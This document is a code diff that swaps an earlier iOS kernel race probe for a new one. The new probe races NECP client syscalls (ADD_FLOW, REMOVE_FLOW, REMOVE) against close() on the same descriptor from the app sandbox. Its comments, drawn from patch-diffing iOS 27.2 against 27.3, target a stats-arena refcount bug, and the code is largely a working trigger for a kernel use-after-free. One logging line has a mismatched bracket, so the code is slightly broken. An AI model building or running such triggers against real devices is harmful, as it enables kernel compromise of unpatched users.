@@ -185,263 +185,307 @@ void ProbeVNLink(void) {
     [[ProbeLog shared] log:@"vnlink: capability done"];
 }
 
-// ---- risky v8 probe: O_UNIQUE vs link churn + PF_SYSTEM kern_control test --
+// ---- risky v9 probe: NECP client flow / stats-arena lifecycle (27-only delta) ----
+//
+// iOS 27.3 changes in bsd/net/necp_client.c (device 27.2 -> 27.3 diff):
+//   - necp_client_remove() and necp_client_remove_flow() now reference the
+//     stats-arena object (nai_use_count > 0 asserts; sizes 379->394, 336->351);
+//     27.0.1/27.2 never touched that object in those teardown paths.
+//   - necp_client_add_flow() grew (994->1032); a 27.3-only string
+//     "necp_defunct_flow_registration" and "preserving resolve registration
+//     across interface-property drop" appeared in the NECP client cluster.
+//   - The 27.3 client teardown at 0xa515090 decrements a refcount on the
+//     object held at client+0x98, releases it at zero and clears the field;
+//     the 27.0.1 counterpart never touches +0x98.
+// Reachable from the app sandbox: necp_open = 501, necp_client_action = 502,
+//   necp_client_action(fd, action, client_id, client_id_len, buffer, size).
+// Actions: 1 ADD, 2 REMOVE, 17 ADD_FLOW, 18 REMOVE_FLOW.
+// ADD_FLOW with stats_request_count=1 creates/maps the skmem stats arena and
+// the kernel writes the user stats address back into stats_requests[0]
+// (offset 52 of the 60-byte request: agent_uuid[16], registration_id[16],
+// flags u16, stats_request_count u16, then flow_stats{type,ver,size,pad,addr}).
+//
+// Phase A (capability): open fd, ADD client with a minimal flags=0 TLV,
+//   sweep candidate sizeof(necp_all_stats) values in ADD_FLOW(stats=1),
+//   log return values, registration_id nonzero, stats uaddr, REMOVE_FLOW.
+// Phase B (race stress): per epoch open a fresh necp fd + ADD client, then
+//   4 workers (ADD_FLOW+REMOVE_FLOW x2, REMOVE client, junk REMOVE_FLOW) are
+//   released; once they signal just-before-syscall, main spins a small delay
+//   and close()s the fd while the actions are in flight.
+//
 
-#import <sys/socket.h>
+#define SYS_NECP_OPEN          501
+#define SYS_NECP_CLIENT_ACTION 502
 
-#ifndef PF_SYSTEM
-#define PF_SYSTEM 32
-#endif
-#ifndef AF_SYSTEM
-#define AF_SYSTEM 32
-#endif
-#ifndef SYSPROTO_CONTROL
-#define SYSPROTO_CONTROL 2
-#endif
-#ifndef AF_SYS_CONTROL
-#define AF_SYS_CONTROL 2
-#endif
+extern long syscall(long, ...);
 
-#define V8A_SECS          12.0
-#define V8B_SECS          10.0
-#define V8_DONE_TIMEOUT   2.0
-#define V8_OU_WORKERS     4
-#define V8_CHURN_WORKERS  2
-#define V8_CTL_WORKERS    4
-#define V8_MAX_IDS        128
+struct p9_worker_arg { int kind; };
 
-static char g_v8_file[PATH_MAX];
-static char g_v8_file2[PATH_MAX];
-static char g_v8_link[PATH_MAX];
+static atomic_int g_p9_stop, g_p9_go, g_p9_ready, g_p9_done;
+static atomic_int g_p9_fd;
+static uint8_t g_p9_cid[16];
+static atomic_int g_p9_stats_size;
 
-static atomic_int g_v8_stop;
-static atomic_int g_v8_go;
-static atomic_int g_v8_done;
-static atomic_int g_v8_fd;
-struct v8_sockaddr_ctl {
-    uint8_t sc_len;
-    uint8_t sc_family;
-    uint16_t ss_sysaddr;
-    uint32_t sc_id;
-    uint32_t sc_unit;
-    uint32_t sc_reserved[5];
-};
-static struct v8_sockaddr_ctl g_v8_sc;
+static atomic_int g_p9_af_ok, g_p9_af_reg, g_p9_af_stats, g_p9_rf_ok;
+static atomic_int g_p9_rm_ok, g_p9_ebadf, g_p9_enoent, g_p9_einval, g_p9_other;
 
-static atomic_int g_v8_ou_ok, g_v8_ou_cap, g_v8_ou_noent, g_v8_ou_other;
-static atomic_int g_v8_link_ok, g_v8_unlink_ok, g_v8_ren_ok, g_v8_churn_other;
-static atomic_int g_v8_conn_ok, g_v8_conn_other;
-
-static void v8_busy_wait_us(int us) {
+static void p9_spin_us(int us) {
     if (us <= 0) return;
     double end = vnl_now() + (double)us / 1e6;
     while (vnl_now() < end) { }
 }
 
-static void *v8_ou_worker(void *arg) {
-    (void)arg;
-    while (!atomic_load(&g_v8_stop)) {
-        errno = 0;
-        int fd = open(g_v8_file, O_RDONLY | O_UNIQUE);
-        int ee = errno;
-        if (fd >= 0) {
-            atomic_fetch_add(&g_v8_ou_ok, 1);
-            close(fd);
-        } else if (ee == ENOTCAPABLE) {
-            atomic_fetch_add(&g_v8_ou_cap, 1);
-        } else if (ee == ENOENT) {
-            atomic_fetch_add(&g_v8_ou_noent, 1);
-        } else {
-            atomic_fetch_add(&g_v8_ou_other, 1);
-        }
+static int p9_uuid_nonzero(const uint8_t *p) {
+    for (int i = 0; i < 16; i++) {
+        if (p[i]) return 1;
     }
-    return NULL;
+    return 0;
 }
 
-static void *v8_churn_worker(void *arg) {
-    (void)arg;
-    while (!atomic_load(&g_v8_stop)) {
-        errno = 0;
-        if (link(g_v8_file, g_v8_link) == 0) atomic_fetch_add(&g_v8_link_ok, 1);
-        if (unlink(g_v8_link) == 0) atomic_fetch_add(&g_v8_unlink_ok, 1);
-        if (rename(g_v8_file, g_v8_file2) == 0) {
-            atomic_fetch_add(&g_v8_ren_ok, 1);
-            if (rename(g_v8_file2, g_v8_file) == 0) atomic_fetch_add(&g_v8_ren_ok, 1);
-        }
-        // keep the primary file present if a rename raced
-        if (access(g_v8_file, F_OK) != 0 && access(g_v8_file2, F_OK) == 0) {
-            rename(g_v8_file2, g_v8_file);
-        }
-        if (access(g_v8_file, F_OK) != 0) {
-            vnl_create(g_v8_file, 1);
-        }
-    }
-    return NULL;
+static long p9_add_flow(int fd, const uint8_t *cid, uint32_t stats_size, uint8_t *buf) {
+    memset(buf, 0, 60);
+    uint16_t flags = 0;
+    uint16_t sc = 1;
+    memcpy(buf + 32, &flags, 2);
+    memcpy(buf + 34, &sc, 2);
+    uint32_t st = 1, sv = 1, ss = stats_size;   // TCP, ver 1
+    memcpy(buf + 36, &st, 4);
+    memcpy(buf + 40, &sv, 4);
+    memcpy(buf + 44, &ss, 4);
+    errno = 0;
+    return syscall(SYS_NECP_CLIENT_ACTION, fd, 17, cid, (size_t)16, buf, (size_t)60);
 }
 
-static void *v8_connect_worker(void *arg) {
-    (void)arg;
+static void *p9_worker(void *arg) {
+    struct p9_worker_arg *wa = (struct p9_worker_arg *)arg;
+    int kind = wa->kind;
     int last = 0;
-    for (;;) {
-        int g = atomic_load(&g_v8_go);
+
+    while (1) {
+        int g = atomic_load(&g_p9_go);
         if (g == last) {
-            if (atomic_load(&g_v8_stop)) break;
-            usleep(30);
+            if (atomic_load(&g_p9_stop)) break;
+            usleep(20);
             continue;
         }
         last = g;
-        int fd = atomic_load(&g_v8_fd);
-        errno = 0;
-        int rr = connect(fd, (struct sockaddr *)&g_v8_sc, sizeof g_v8_sc);
-        int ee = errno;
-        if (rr == 0) atomic_fetch_add(&g_v8_conn_ok, 1);
-        else if (ee != EISCONN && ee != EOPNOTSUPP && ee != EALREADY) atomic_fetch_add(&g_v8_conn_other, 1);
-        atomic_fetch_add(&g_v8_done, 1);
+
+        int fd = atomic_load(&g_p9_fd);
+        uint8_t cid[16];
+        memcpy(cid, g_p9_cid, 16);
+        uint32_t ss = (uint32_t)atomic_load(&g_p9_stats_size);
+
+        atomic_fetch_add(&g_p9_ready, 1);
+
+        if (kind == 0 || kind == 1) {
+            uint8_t buf[60];
+            long r = p9_add_flow(fd, cid, ss, buf);
+            int e = errno;
+            if (r == 0) {
+                atomic_fetch_add(&g_p9_af_ok, 1);
+                uint8_t regid[16];
+                memcpy(regid, buf + 16, 16);
+                uint64_t su = 0;
+                memcpy(&su, buf + 52, 8);
+                if (su) atomic_fetch_add(&g_p9_af_stats, 1);
+                if (p9_uuid_nonzero(regid)) {
+                    atomic_fetch_add(&g_p9_af_reg, 1);
+                    errno = 0;
+                    long r2 = syscall(SYS_NECP_CLIENT_ACTION, fd, 18, regid, (size_t)16, NULL, (size_t)0);
+                    int e2 = errno;
+                    if (r2 == 0) atomic_fetch_add(&g_p9_rf_ok, 1);
+                    else if (e2 == EBADF) atomic_fetch_add(&g_p9_ebadf, 1);
+                    else if (e2 == ENOENT) atomic_fetch_add(&g_p9_enoent, 1);
+                    else if (e2 == EINVAL) atomic_fetch_add(&g_p9_einval, 1);
+                    else atomic_fetch_add(&g_p9_other, 1);
+                }
+            } else if (e == EBADF) atomic_fetch_add(&g_p9_ebadf, 1);
+            else if (e == ENOENT) atomic_fetch_add(&g_p9_enoent, 1);
+            else if (e == EINVAL) atomic_fetch_add(&g_p9_einval, 1);
+            else atomic_fetch_add(&g_p9_other, 1);
+        } else if (kind == 2) {
+            errno = 0;
+            long r = syscall(SYS_NECP_CLIENT_ACTION, fd, 2, cid, (size_t)16, NULL, (size_t)0);
+            int e = errno;
+            if (r == 0) atomic_fetch_add(&g_p9_rm_ok, 1);
+            else if (e == EBADF) atomic_fetch_add(&g_p9_ebadf, 1);
+            else if (e == ENOENT) atomic_fetch_add(&g_p9_enoent, 1);
+            else if (e == EINVAL) atomic_fetch_add(&g_p9_einval, 1);
+            else atomic_fetch_add(&g_p9_other, 1);
+        } else {
+            uint8_t fid[16];
+            for (int i = 0; i < 16; i++) fid[i] = (uint8_t)(0x41 + i);
+            errno = 0;
+            long r = syscall(SYS_NECP_CLIENT_ACTION, fd, 18, fid, (size_t)16, NULL, (size_t)0);
+            int e = errno;
+            if (r == 0) atomic_fetch_add(&g_p9_rf_ok, 1);
+            else if (e == EBADF) atomic_fetch_add(&g_p9_ebadf, 1);
+            else if (e == ENOENT) atomic_fetch_add(&g_p9_enoent, 1);
+            else if (e == EINVAL) atomic_fetch_add(&g_p9_einval, 1);
+            else atomic_fetch_add(&g_p9_other, 1);
+        }
+
+        atomic_fetch_add(&g_p9_done, 1);
     }
     return NULL;
 }
 
 void ProbeVNLinkRace(void) {
-    NSArray *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
-    if (!docs.count) { [[ProbeLog shared] log:@"probe8: no Documents"]; return; }
-    NSString *base = [docs[0] stringByAppendingPathComponent:@"probe8"];
-    NSFileManager *fm = [NSFileManager defaultManager];
-    [fm removeItemAtPath:base error:nil];
-    [fm createDirectoryAtPath:base withIntermediateDirectories:YES attributes:nil error:nil];
+    [[ProbeLog shared] log:@"probe9: start (v9) NECP client flow/stats-arena lifecycle + close race"];
 
-    snprintf(g_v8_file, sizeof g_v8_file, "%s/f", base.UTF8String);
-    snprintf(g_v8_file2, sizeof g_v8_file2, "%s/f2", base.UTF8String);
-    snprintf(g_v8_link, sizeof g_v8_link, "%s/g", base.UTF8String);
-
-    [[ProbeLog shared] log:@"probe8: start (v8) O_UNIQUE vs link/rename churn + PF_SYSTEM kern_control test"];
-
-    // ================= Phase A: O_UNIQUE open vs link/unlink/rename churn ====
+    // ================= Phase A: NECP capability =================
     {
-        vnl_create(g_v8_file, 1);
-        atomic_store(&g_v8_stop, 0);
-        atomic_store(&g_v8_ou_ok, 0); atomic_store(&g_v8_ou_cap, 0);
-        atomic_store(&g_v8_ou_noent, 0); atomic_store(&g_v8_ou_other, 0);
-        atomic_store(&g_v8_link_ok, 0); atomic_store(&g_v8_unlink_ok, 0);
-        atomic_store(&g_v8_ren_ok, 0); atomic_store(&g_v8_churn_other, 0);
-        pthread_t th[V8_OU_WORKERS + V8_CHURN_WORKERS];
-        int n = 0;
-        for (int i = 0; i < V8_OU_WORKERS; i++) {
-            if (pthread_create(&th[n], NULL, v8_ou_worker, NULL) == 0) n++;
-        }
-        for (int i = 0; i < V8_CHURN_WORKERS; i++) {
-            if (pthread_create(&th[n], NULL, v8_churn_worker, NULL) == 0) n++;
-        }
-        [[ProbeLog shared] log:@"probe8: phaseA O_UNIQUE workers=%d churn=%d max=%.0fs",
-            V8_OU_WORKERS, V8_CHURN_WORKERS, V8A_SECS];
-        double t0 = vnl_now(), tlast = t0;
-        while (vnl_now() - t0 < V8A_SECS) {
-            usleep(200000);
-            double tl = vnl_now();
-            if (tl - tlast >= 4.0) {
-                tlast = tl;
-                [[ProbeLog shared] log:@"probe8: phaseA t=%.0fs ou{ok=%d,notcap=%d,enoent=%d,other=%d} churn{link=%d,unlink=%d,ren=%d}",
-                    tl - t0, atomic_load(&g_v8_ou_ok), atomic_load(&g_v8_ou_cap),
-                    atomic_load(&g_v8_ou_noent), atomic_load(&g_v8_ou_other),
-                    atomic_load(&g_v8_link_ok), atomic_load(&g_v8_unlink_ok), atomic_load(&g_v8_ren_ok)];
-            }
-        }
-        atomic_store(&g_v8_stop, 1);
-        for (int i = 0; i < n; i++) pthread_join(th[i], NULL);
-        [[ProbeLog shared] log:@"probe8: phaseA done ou{ok=%d,notcap=%d,enoent=%d,other=%d} churn{link=%d,unlink=%d,ren=%d}",
-            atomic_load(&g_v8_ou_ok), atomic_load(&g_v8_ou_cap),
-            atomic_load(&g_v8_ou_noent), atomic_load(&g_v8_ou_other),
-            atomic_load(&g_v8_link_ok), atomic_load(&g_v8_unlink_ok), atomic_load(&g_v8_ren_ok)];
-        unlink(g_v8_file); unlink(g_v8_file2); unlink(g_v8_link);
-    }
+        uint8_t params[9];
+        params[0] = 250;                 // NECP_CLIENT_PARAMETER_FLAGS
+        uint32_t tlvlen = 4;
+        uint32_t flagsv = 0;
+        memcpy(params + 1, &tlvlen, 4);
+        memcpy(params + 5, &flagsv, 4);
 
-    // ================= Phase B: PF_SYSTEM SYSPROTO_CONTROL enumeration ======
-    int ids[8]; int nids = 0;
-    int n_sock_fail = 0, n_enoent = 0, n_eperm = 0, n_eacces = 0, n_eproto = 0, n_other = 0;
-    [[ProbeLog shared] log:@"probe8: phaseB enumerate PF_SYSTEM SYSPROTO_CONTROL ids 1..%d", V8_MAX_IDS];
-    for (int id = 1; id <= V8_MAX_IDS; id++) {
-        int fd = socket(PF_SYSTEM, SOCK_DGRAM, SYSPROTO_CONTROL);
-        if (fd < 0) { n_sock_fail++; if (n_sock_fail <= 3) [[ProbeLog shared] log:@"probe8: socket(PF_SYSTEM) fail errno=%d(%s)", errno, strerror(errno)]; continue; }
-        struct v8_sockaddr_ctl sc;
-        memset(&sc, 0, sizeof sc);
-        sc.sc_len = sizeof sc;
-        sc.sc_family = AF_SYSTEM;
-        sc.ss_sysaddr = AF_SYS_CONTROL;
-        sc.sc_id = (u_int32_t)id;
-        sc.sc_unit = 0;
         errno = 0;
-        int r = connect(fd, (struct sockaddr *)&sc, sizeof sc);
-        int ee = errno;
-        if (r == 0) {
-            if (nids < 8) ids[nids++] = id;
-            [[ProbeLog shared] log:@"probe8: KCTL REACHABLE id=%d unit=0 connect=0", id];
-        } else if (ee == ENOENT) n_enoent++;
-        else if (ee == EPERM) n_eperm++;
-        else if (ee == EACCES) n_eacces++;
-        else if (ee == EPROTOTYPE) n_eproto++;
-        else { n_other++; if (n_other <= 10) [[ProbeLog shared] log:@"probe8: kctl id=%d connect errno=%d(%s)", id, ee, strerror(ee)]; }
-        close(fd);
-    }
-    [[ProbeLog shared] log:@"probe8: phaseB done socket_fail=%d reachable=%d enoent=%d eperm=%d eacces=%d eproto=%d other=%d",
-        n_sock_fail, nids, n_enoent, n_eperm, n_eacces, n_eproto, n_other];
+        long fd = syscall(SYS_NECP_OPEN, 0);
+        int e = errno;
+        [[ProbeLog shared] log:@"probe9: A necp_open(0) -> fd=%ld errno=%d", fd, e];
 
-    // ================= Phase C: concurrent connect() on same PF_SYSTEM socket
-    if (nids > 0) {
-        int use_ids[4]; int nu = 0;
-        for (int i = 0; i < nids && nu < 4; i++) use_ids[nu++] = ids[i];
-        [[ProbeLog shared] log:@"probe8: phaseC racing %d connect workers per epoch on accessible ids=%d,%d,%d,%d max=%.0fs",
-            V8_CTL_WORKERS, use_ids[0], nu > 1 ? use_ids[1] : 0, nu > 2 ? use_ids[2] : 0, nu > 3 ? use_ids[3] : 0, V8B_SECS];
+        if (fd >= 0) {
+            uint8_t cid[16];
+            memset(cid, 0, 16);
+            errno = 0;
+            long r = syscall(SYS_NECP_CLIENT_ACTION, fd, 1, cid, (size_t)16, params, (size_t)9);
+            e = errno;
+            [[ProbeLog shared] log:@"probe9: A ADD client -> r=%ld errno=%d cid_nz=%d",
+                r, e, p9_uuid_nonzero(cid)];
 
-        pthread_t cth[V8_CTL_WORKERS];
-        int cstarted = 0;
-        atomic_store(&g_v8_stop, 0);
-        atomic_store(&g_v8_go, 0);
-        atomic_store(&g_v8_done, 0);
-        atomic_store(&g_v8_fd, -1);
-        atomic_store(&g_v8_conn_ok, 0); atomic_store(&g_v8_conn_other, 0);
-        for (int i = 0; i < V8_CTL_WORKERS; i++) {
-            if (pthread_create(&cth[i], NULL, v8_connect_worker, NULL) == 0) cstarted++;
+            if (r == 0 && p9_uuid_nonzero(cid)) {
+                static const uint32_t sizes[] = { 152, 144, 160, 136, 168, 176, 184, 192, 208, 224, 128, 120 };
+                uint32_t good = 0;
+                for (size_t i = 0; i < sizeof(sizes) / sizeof(sizes[0]); i++) {
+                    uint8_t buf[60];
+                    long fr = p9_add_flow((int)fd, cid, sizes[i], buf);
+                    int fe = errno;
+                    uint8_t regid[16];
+                    memcpy(regid, buf + 16, 16);
+                    uint64_t su = 0;
+                    memcpy(&su, buf + 52, 8);
+                    [[ProbeLog shared] log:@"probe9: A ADD_FLOW sz=%u -> r=%ld errno=%d reg_nz=%d stats=%d",
+                        sizes[i], fr, fe, p9_uuid_nonzero(regid), (su != 0)];
+                    if (fr == 0 && p9_uuid_nonzero(regid)) {
+                        errno = 0;
+                        long rr = syscall(SYS_NECP_CLIENT_ACTION, fd, 18, regid, (size_t)16, NULL, (size_t)0);
+                        int re = errno;
+                        [[ProbeLog shared] log:@"probe9: A REMOVE_FLOW -> r=%ld errno=%d", rr, re];
+                    }
+                    if (fr == 0 && su != 0) {
+                        good = sizes[i];
+                        break;
+                    }
+                }
+                atomic_store(&g_p9_stats_size, good ? (int)good : 152);
+                [[ProbeLog shared] log:@"probe9: A stats_size=%u", good ? good : 152];
+
+                errno = 0;
+                long rr = syscall(SYS_NECP_CLIENT_ACTION, fd, 2, cid, (size_t)16, NULL, (size_t)0);
+                e = errno;
+                [[ProbeLog shared] log:@"probe9: A REMOVE client -> r=%ld errno=%d", rr, e];
+            } else {
+                atomic_store(&g_p9_stats_size, 152);
+            }
+            close((int)fd);
+        } else {
+            atomic_store(&g_p9_stats_size, 152);
         }
-        long epochs = 0;
+    }
+
+    // ================= Phase B: race ADD_FLOW/REMOVE_FLOW/REMOVE vs close ====
+    {
+        enum { P9_WORKERS = 4, P9_MAX_EPOCHS = 4000 };
+        static struct p9_worker_arg wargs[P9_WORKERS];
+        pthread_t th[P9_WORKERS];
+        int started = 0;
+        atomic_store(&g_p9_stop, 0);
+        atomic_store(&g_p9_go, 0);
+        atomic_store(&g_p9_ready, 0);
+        atomic_store(&g_p9_done, 0);
+        atomic_store(&g_p9_fd, -1);
+        for (int i = 0; i < P9_WORKERS; i++) {
+            wargs[i].kind = i; // 0,1: ADD_FLOW+REMOVE_FLOW; 2: REMOVE client; 3: junk REMOVE_FLOW
+            if (pthread_create(&th[i], NULL, p9_worker, &wargs[i]) == 0) started++;
+        }
+        [[ProbeLog shared] log:@"probe9: B race workers=%d max=4000 epochs/12s", started];
+
+        uint8_t params[9];
+        params[0] = 250;
+        uint32_t tlvlen = 4;
+        memcpy(params + 1, &tlvlen, 4);
+        uint32_t flagsv = 0;
+        memcpy(params + 5, &flagsv, 4);
+
+        long epochs = 0, addfail = 0;
+        long last_epoch = 0;
         double t0 = vnl_now(), tlast = t0;
-        int cur = 0;
-        while (cstarted > 0 && (vnl_now() - t0) < V8B_SECS) {
-            int id = use_ids[cur % nu]; cur++;
-            int fd = socket(PF_SYSTEM, SOCK_DGRAM, SYSPROTO_CONTROL);
-            if (fd < 0) { usleep(1000); continue; }
-            memset(&g_v8_sc, 0, sizeof g_v8_sc);
-            g_v8_sc.sc_len = sizeof g_v8_sc;
-            g_v8_sc.sc_family = AF_SYSTEM;
-            g_v8_sc.ss_sysaddr = AF_SYS_CONTROL;
-            g_v8_sc.sc_id = (u_int32_t)id;
-            g_v8_sc.sc_unit = 0;
-            atomic_store(&g_v8_fd, fd);
-            atomic_store(&g_v8_done, 0);
+        while (started > 0 && epochs < P9_MAX_EPOCHS && (vnl_now() - t0) < 12.0) {
+            uint8_t cid[16];
+            memset(cid, 0, 16);
+            errno = 0;
+            long fd = syscall(SYS_NECP_OPEN, 0);
+            if (fd < 0) { addfail++; usleep(50); continue; }
+            errno = 0;
+            long ar = syscall(SYS_NECP_CLIENT_ACTION, fd, 1, cid, (size_t)16, params, (size_t)9);
+            if (ar != 0) {
+                addfail++;
+                close((int)fd);
+                usleep(50);
+                continue;
+            }
+            memcpy(g_p9_cid, cid, 16);
+            atomic_store(&g_p9_fd, (int)fd);
+            atomic_store(&g_p9_ready, 0);
+            atomic_store(&g_p9_done, 0);
             epochs++;
-            atomic_store(&g_v8_go, (int)epochs);
-            double tg = vnl_now();
-            while (atomic_load(&g_v8_done) < cstarted && (vnl_now() - tg) < V8_DONE_TIMEOUT) usleep(50);
-            if (atomic_load(&g_v8_done) < cstarted) {
-                [[ProbeLog shared] log:@"probe8: phaseC STALL epoch=%ld done=%d/%d id=%d",
-                    epochs, atomic_load(&g_v8_done), cstarted, id];
-                atomic_store(&g_v8_stop, 1);
+            last_epoch = epochs;
+            atomic_store(&g_p9_go, (int)epochs);
+
+            double tr = vnl_now();
+            while (atomic_load(&g_p9_ready) < started && (vnl_now() - tr) < 0.5) { }
+            if (atomic_load(&g_p9_ready) < started) {
+                [[ProbeLog shared] log:@"probe9: B READY-STALL epoch=%ld ready=%d/%d",
+                    epochs, atomic_load(&g_p9_ready), started];
+                atomic_store(&g_p9_stop, 1);
+                close((int)fd);
                 break;
             }
-            close(fd);
+            p9_spin_us((int)(epochs % 40) * 2);
+            close((int)fd);
+
+            double td = vnl_now();
+            while (atomic_load(&g_p9_done) < started && (vnl_now() - td) < 1.0) usleep(20);
+            if (atomic_load(&g_p9_done) < started) {
+                [[ProbeLog shared] log:@"probe9: B DONE-STALL epoch=%ld done=%d/%d",
+                    epochs, atomic_load(&g_p9_done), started];
+                atomic_store(&g_p9_stop, 1);
+                break;
+            }
+
             double tl = vnl_now();
             if (tl - tlast >= 4.0) {
                 tlast = tl;
-                [[ProbeLog shared] log:@"probe8: phaseC t=%.0fs epochs=%ld conn_ok=%d conn_other=%d",
-                    tl - t0, epochs, atomic_load(&g_v8_conn_ok), atomic_load(&g_v8_conn_other)];
+                [[ProbeLog shared] log:@"probe9: B t=%.0fs ep=%ld addfail=%ld af{ok=%d,reg=%d,stats=%d} rf=%d rm=%d ebadf=%d enoent=%d einval=%d other=%d",
+                    tl - t0, epochs, addfail,
+                    atomic_load(&g_p9_af_ok), atomic_load(&g_p9_af_reg), atomic_load(&g_p9_af_stats),
+                    atomic_load(&g_p9_rf_ok), atomic_load(&g_p9_rm_ok),
+                    atomic_load(&g_p9_ebadf), atomic_load(&g_p9_enoent),
+                    atomic_load(&g_p9_einval), atomic_load(&g_p9_other));
             }
         }
-        atomic_store(&g_v8_stop, 1);
-        for (int i = 0; i < cstarted; i++) pthread_join(cth[i], NULL);
-        [[ProbeLog shared] log:@"probe8: phaseC done epochs=%ld conn_ok=%d conn_other=%d",
-            epochs, atomic_load(&g_v8_conn_ok), atomic_load(&g_v8_conn_other)];
-    } else {
-        [[ProbeLog shared] log:@"probe8: phaseC skipped (no reachable kern_control) - connect() race not run"];
+        atomic_store(&g_p9_stop, 1);
+        [[ProbeLog shared] log:@"probe9: B done ep=%ld addfail=%ld af{ok=%d,reg=%d,stats=%d} rf=%d rm=%d ebadf=%d enoent=%d einval=%d other=%d",
+            last_epoch, addfail,
+            atomic_load(&g_p9_af_ok), atomic_load(&g_p9_af_reg), atomic_load(&g_p9_af_stats),
+            atomic_load(&g_p9_rf_ok), atomic_load(&g_p9_rm_ok),
+            atomic_load(&g_p9_ebadf), atomic_load(&g_p9_enoent),
+            atomic_load(&g_p9_einval), atomic_load(&g_p9_other));
+        for (int i = 0; i < started; i++) pthread_join(th[i], NULL);
     }
 
-    [[ProbeLog shared] log:@"probe8: done"];
-    [fm removeItemAtPath:base error:nil];
+    [[ProbeLog shared] log:@"probe9: done"];
 }
